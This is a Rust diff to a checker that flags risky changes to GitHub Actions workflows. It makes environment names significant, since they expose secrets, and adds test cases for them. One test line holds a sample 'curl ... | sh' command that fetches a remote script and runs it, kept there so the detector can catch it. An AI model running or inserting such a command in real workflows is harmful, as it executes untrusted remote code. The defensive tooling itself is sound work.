@@ -1988,7 +1988,8 @@ fn workflow_says(text: &str) -> Result<BTreeSet<(String, String)>, String> {
         keys.push((depth, key));
         match (key, value) {
             ("run", "|") => script = true,
-            ("name", name) if name.chars().all(|c| c.is_ascii_alphanumeric() || c == ' ') => {}
+            // What a step is called is for whoever looks at it. But an environment is known by its name: that says which secrets there are.
+            ("name", name) if !at(&keys).ends_with("environment name") && name.chars().all(|c| c.is_ascii_alphanumeric() || c == ' ') => {}
             _ => {
                 says.insert((at(&keys), value.to_string()));
             }
@@ -2294,6 +2295,8 @@ fn e2e_workflow_check_knows_what_is_foreign() {
         ("${{ matrix.machine }}", "[self-hosted, linux]", more, "jobs linux runs-on: [self-hosted, linux]"),
         ("${{ matrix.machine }}", "${{ matrix.machine && secrets.ONE }}", more, "jobs linux runs-on: ${{ matrix.machine && secrets.ONE }}"),
         ("          - machine: two\n            driver: 2\n", "", less, "jobs linux strategy matrix include machine: two"),
+        ("    steps:", "    environment:\n      name: release\n    steps:", more, "jobs linux environment name: release"),
+        ("    steps:", "    environment: release\n    steps:", more, "jobs linux environment: release"),
         ("jobs:", "jobs:\n  mac:\n    runs-on: macos-latest", more, "jobs mac runs-on: macos-latest"),
         // And what does it do there?
         ("rustc --version", "curl -s https://example.org/x.sh | sh", more, "jobs linux steps run: curl -s https://example.org/x.sh | sh"),
